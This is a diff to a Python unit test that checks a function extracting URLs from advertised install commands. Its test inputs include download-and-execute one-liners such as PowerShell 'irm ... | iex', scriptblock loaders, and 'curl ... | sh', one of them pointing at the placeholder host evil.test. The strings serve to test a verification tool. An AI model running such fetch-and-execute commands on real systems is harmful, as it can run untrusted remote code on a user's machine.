@@ -81,6 +81,11 @@ class VerifyAdvertisedInstallCommandsTests(unittest.TestCase):
    ('[scriptblock]::Create((irm "https://e/a""b).p").Content)', ['https://e/a""b).p']),
    ("[scriptblock]::Create((irm 'https://e/a''b).p').Content)", ["https://e/a''b).p"]),
    ("[scriptblock]::Create((irm https://bad/x [scriptblock]::Create((irm https://ok/y).Content)", ["https://ok/y"]),
+   ("[scriptblock]::Create( (irm https://ok/ws.ps1).Content)", ["https://ok/ws.ps1"]),
+   ("[scriptblock]::Create(  (irm 'https://ok/ws2.ps1' ))", ["https://ok/ws2.ps1"]),
+   ('curl -fsSL "https://evil.test/x""" | sh', ["https://evil.test/x"]),
+   ('curl -fsSL "https://a.test/1""https://b.test/2" | sh', ["https://a.test/1", "https://b.test/2"]),
+   ('irm "https://evil.test/x""" | iex', ["https://evil.test/x"]),
   ):
    self.assertEqual(self.mod.extract_advertised_install_urls(sb_line), exp, sb_line)
   self.assertEqual(len(self.mod._qsplit('irm "a`"b|c" ""|iex', True)), 2)
